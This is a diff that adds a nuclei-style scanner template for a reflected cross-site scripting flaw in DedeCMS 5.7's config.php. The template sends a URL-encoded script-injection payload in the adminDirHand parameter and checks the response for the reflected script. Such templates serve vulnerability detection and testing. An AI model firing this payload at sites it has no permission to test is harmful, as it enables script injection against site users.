@@ -1,0 +1,37 @@
+id: dedecms-config-xss
+name: DedeCMS 5.7 - Cross-Site Scripting
+author: ritikchaddha
+severity: high
+description: DeDeCMS 5.7 contains a cross-site scripting vulnerability in the '/include/dialog/config.php' file. An attacker can execute arbitrary script in the browser of an unsuspecting user in the context of the affected site.
+tags:
+- dedecms
+- xss
+- vuln
+- nuclei
+references:
+- https://www.zilyun.com/8665.html
+- https://www.60ru.com/161.html
+- https://www.cnblogs.com/milantgh/p/3615853.html
+info:
+  cwe-id: CWE-80
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /include/dialog/config.php?adminDirHand=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - location='../../</script><script>alert(document.domain)</script>
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
